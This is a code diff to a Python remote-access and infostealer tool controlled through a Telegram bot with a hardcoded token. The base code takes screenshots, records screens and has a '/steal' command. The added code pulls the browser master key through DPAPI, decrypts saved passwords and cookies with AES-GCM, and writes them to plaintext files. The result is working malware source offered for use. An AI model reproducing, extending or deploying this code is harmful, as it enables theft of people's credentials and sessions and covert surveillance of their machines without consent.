@@ -8,6 +8,8 @@ import glob
 import re
 import zipfile
 import socket
+import base64
+import sqlite3
 import platform
 import threading
 import subprocess
@@ -17,12 +19,14 @@ import mss
 import imageio
 import imageio_ffmpeg
 import psutil
+import win32crypt
+from Crypto.Cipher import AES
 from PIL import ImageGrab
 
 # ================= НАСТРОЙКИ =================
 BOT_TOKEN = "8865847420:AAEMkiEeZ1j_2oBJBiyfVPW_1WKFMhI3Hco"
 CHANNEL_ID = "-1004391078050"
-ALLOWED_USER = None   # None = любой; или свой user_id для ограничения
+ALLOWED_USER = None
 # ============================================
 
 API = f"https://api.telegram.org/bot{BOT_TOKEN}"
@@ -85,7 +89,7 @@ def take_screenshot():
     except Exception:
         return None
 
-# ================= /gs (ВИДЕО + ЗВУК + ВСЕ МОНИТОРЫ) =================
+# ================= /gs =================
 
 def grab_all_monitors(sct):
     monitors = sct.monitors[1:]
@@ -234,7 +238,74 @@ def record_screen(duration=30, fps=10):
     finally:
         _recording_lock.release()
 
-# ================= /steal =================
+# ================= /steal + ДЕШИФРОВКА =================
+
+def get_master_key(local_state_path):
+    try:
+        import json
+        with open(local_state_path, "r", encoding="utf-8") as f:
+            local_state = json.load(f)
+        enc_key = base64.b64decode(local_state["os_crypt"]["encrypted_key"])
+        enc_key = enc_key[5:]  # "DPAPI"
+        return win32crypt.CryptUnprotectData(enc_key, None, None, None, 0)[1]
+    except Exception:
+        return None
+
+def decrypt_value(enc, master_key):
+    try:
+        if enc[:3] in (b"v10", b"v20"):
+            nonce = enc[3:15]
+            ciphertext = enc[15:-16]
+            tag = enc[-16:]
+            cipher = AES.new(master_key, AES.MODE_GCM, nonce=nonce)
+            return cipher.decrypt_and_verify(ciphertext, tag).decode("utf-8", errors="ignore")
+        return win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1].decode("utf-8", errors="ignore")
+    except Exception:
+        return None
+
+def dump_passwords(db_path, master_key):
+    out = []
+    tmp = db_path + ".tmp"
+    try:
+        shutil.copy2(db_path, tmp)
+        conn = sqlite3.connect(tmp)
+        cur = conn.cursor()
+        cur.execute("SELECT origin_url, username_value, password_value FROM logins")
+        for url, user, enc_pw in cur.fetchall():
+            if enc_pw:
+                pw = decrypt_value(enc_pw, master_key)
+                out.append(f"{url} | {user} | {pw}")
+        conn.close()
+    except Exception:
+        pass
+    finally:
+        try:
+            os.remove(tmp)
+        except Exception:
+            pass
+    return "\n".join(out)
+
+def dump_cookies(db_path, master_key):
+    out = []
+    tmp = db_path + ".tmp"
+    try:
+        shutil.copy2(db_path, tmp)
+        conn = sqlite3.connect(tmp)
+        cur = conn.cursor()
+        cur.execute("SELECT host_key, name, encrypted_value FROM cookies")
+        for host, name, enc in cur.fetchall():
+            if enc:
+                val = decrypt_value(enc, master_key)
+                out.append(f"{host}\t{name}\t{val}")
+        conn.close()
+    except Exception:
+        pass
+    finally:
+        try:
+            os.remove(tmp)
+        except Exception:
+            pass
+    return "\n".join(out)
 
 def copy_if_exists(src, dst):
     try:
@@ -260,11 +331,15 @@ def collect_browser_data(out_dir):
             continue
         browser_out = os.path.join(out_dir, "browsers", name)
         os.makedirs(browser_out, exist_ok=True)
-        copy_if_exists(os.path.join(base, "Local State"), os.path.join(browser_out, "Local State"))
+        local_state = os.path.join(base, "Local State")
+        copy_if_exists(local_state, os.path.join(browser_out, "Local State"))
+        master_key = get_master_key(local_state)
+
         profile_dirs = []
         for p in glob.glob(os.path.join(base, "Default")) + glob.glob(os.path.join(base, "Profile *")):
             if os.path.isdir(p):
                 profile_dirs.append(p)
+
         for pdir in profile_dirs:
             prof_name = os.path.basename(pdir)
             prof_out = os.path.join(browser_out, prof_name)
@@ -273,6 +348,15 @@ def collect_browser_data(out_dir):
                 copy_if_exists(os.path.join(pdir, fname), os.path.join(prof_out, fname))
             copy_if_exists(os.path.join(pdir, "Network", "Cookies"),
                            os.path.join(prof_out, "Network_Cookies"))
+            if master_key:
+                login = os.path.join(pdir, "Login Data")
+                if os.path.exists(login):
+                    with open(os.path.join(prof_out, "passwords_decrypted.txt"), "w", encoding="utf-8") as f:
+                        f.write(dump_passwords(login, master_key))
+                cookies = os.path.join(pdir, "Cookies")
+                if os.path.exists(cookies):
+                    with open(os.path.join(prof_out, "cookies_decrypted.txt"), "w", encoding="utf-8") as f:
+                        f.write(dump_cookies(cookies, master_key))
 
 def collect_wifi_passwords():
     lines = []
